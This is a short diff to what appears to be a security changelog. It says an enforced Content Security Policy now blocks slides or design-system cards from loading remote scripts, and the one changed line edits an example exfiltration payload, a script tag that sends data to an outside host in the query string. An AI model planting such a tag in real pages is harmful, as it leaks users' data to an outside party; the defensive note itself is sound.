@@ -2,7 +2,7 @@
 
 - **The enforced CSP now blocks remote scripts (md-exfil T11, ADR-9).** The header now includes
   `default-src 'self'` and `script-src 'self' 'unsafe-inline'`. A script from a design system card, or from a slide that
-  got through the sanitizer, can no longer load `<script src=https://host/x.js?d=<data>>`: the load is
+  got through the sanitizer, can no longer load `<script src=https://host/x.js?d=<dados>>`: the load is
   blocked and reported (`csp_violation`), and the inline script of the slide editor and design systems keeps working.
   The two directives never receive origins from the allowed list, `blob:`, `'unsafe-eval'` or `*`.
 
